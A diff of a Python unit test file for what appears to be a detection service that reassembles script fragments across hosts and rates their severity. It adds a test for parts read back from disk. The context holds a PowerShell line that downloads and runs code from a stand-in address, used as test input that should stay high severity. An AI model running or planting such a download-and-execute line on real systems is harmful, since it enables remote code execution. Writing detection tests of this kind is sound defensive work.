@@ -356,6 +356,24 @@ class ScriptInParts(unittest.TestCase):                                    # 202
         self.assertEqual({"medium"}, {f.severity for f in rows}, [f.title for f in rows if f.severity != "medium"])
         self.assertEqual({"fleet-routine"}, {f.lowered_by["rule"] for f in rows})
 
+    def test_parts_read_from_disk_are_put_back_together_too(self):
+        # A real case's rows are read from disk (raw_results.Rows), where a part keeps only its
+        # hash and row and its text is read back: the case held 632 M chars of parts, and a
+        # cap on kept text left it 215 high while the in-memory tests passed (2026-12-16).
+        import tempfile
+        from services import raw_results
+        rows = [r for h in range(1, 13) for d in (1, 2, 3, 4) for r in script_rows(h, d)]
+        with tempfile.TemporaryDirectory() as td:
+            path = os.path.join(td, "raw_results.json")
+            w = raw_results.Writer(path)
+            w.rows(HAY, rows)
+            w.close()
+            ents, rels = map_agentic(raw_results.open_payload(path), run_id="r1")
+        g = correlate.assemble("c", [(ents, rels)], ["r1"], min_severity="medium", window=None)
+        found = titled(g, WINAPI)
+        self.assertTrue(found)
+        self.assertEqual({"medium"}, {f.severity for f in found})
+
     def test_a_line_added_to_the_script_on_one_host_stays_high(self):
         odd = script_rows(5, 3, SCRIPT + "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a')\r\n")
         g = self.fleet(extra=odd, skip=(5, 3))
